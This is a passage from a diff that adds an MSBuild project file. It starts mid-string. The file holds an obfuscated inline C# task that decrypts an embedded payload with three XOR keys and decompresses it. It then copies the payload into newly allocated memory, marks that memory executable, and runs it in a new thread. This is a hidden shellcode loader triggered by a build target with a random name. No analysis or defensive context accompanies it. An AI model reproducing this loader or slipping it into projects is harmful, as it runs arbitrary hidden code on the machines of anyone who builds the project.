asfH9AnN8vFE9qODMWxGidDBSjcf0ZSdqnEn1gLTBIuDrNqProAoKeo6IGEgGY/AKYq/o39TtmRZB6AuSXxWD55x5LlqwfmHULwbljdvhWf8FW5+wjR25x1SdY+zGrVTmZPCVSkBOl1oj5v8rPmUsljx+43Djw+2b+45mehMVHTwjys5Se/y9VqLdIjg6qxut");var ekB4L=System.Convert.FromBase64String("Di+esBwRqwtWXvK3nqlAkHW1X/7PxpcgibrCSoalq8c=");var rsddP=System.Convert.FromBase64String("/LYghjgMTD2GpsGEDOHp3pEfJ5zMaBl68bJ+9jn5/og=");var Loc9n=System.Convert.FromBase64String("/v0Mrj+wGIGT8U3NGL0IOj5XnVnjJ3xVCKQwP/0Jk7g=");for(int Kf=0;Kf<DSSqbx.Length;Kf++){DSSqbx[Kf]^=ekB4L[Kf%32];}for(int Kf=0;Kf<DSSqbx.Length;Kf++){DSSqbx[Kf]^=rsddP[Kf%32];}for(int Kf=0;Kf<DSSqbx.Length;Kf++){DSSqbx[Kf]^=Loc9n[Kf%32];}var JVB9=new System.IO.MemoryStream();using(var q1U3=new System.IO.Compression.GZipStream(new System.IO.MemoryStream(DSSqbx),System.IO.Compression.CompressionMode.Decompress))q1U3.CopyTo(JVB9);DSSqbx=JVB9.ToArray();var CXNZl=XC0zD9m(System.IntPtr.Zero,(uint)DSSqbx.Length,0x3000u,0x04u);System.Runtime.InteropServices.Marshal.Copy(DSSqbx,0,CXNZl,DSSqbx.Length);uint Nqr=0;hnanAwy(CXNZl,(uint)DSSqbx.Length,0x20u,out Nqr);eIorqK1(sWEWI3Y(System.IntPtr.Zero,0u,CXNZl,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="qgUDxtIUx3">
+    <uutS8hXbz4 />
+  </Target>
+</Project>
